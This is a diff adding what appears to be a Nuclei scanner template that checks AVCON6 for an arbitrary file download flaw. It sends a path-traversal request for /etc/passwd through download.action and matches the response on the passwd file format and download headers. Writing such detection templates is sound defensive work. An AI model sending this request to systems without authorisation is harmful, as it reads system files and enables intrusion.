@@ -1,0 +1,28 @@
+id: avcon6-lfi
+info:
+  name: AVCON6 - Arbitrary File Download
+  severity: high
+  tags:
+  - avcon6
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/download.action?filename=../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: header
+    condition: and
+    words:
+    - application/octet-stream
+    - filename=
+  - type: status
+    status:
+    - 200
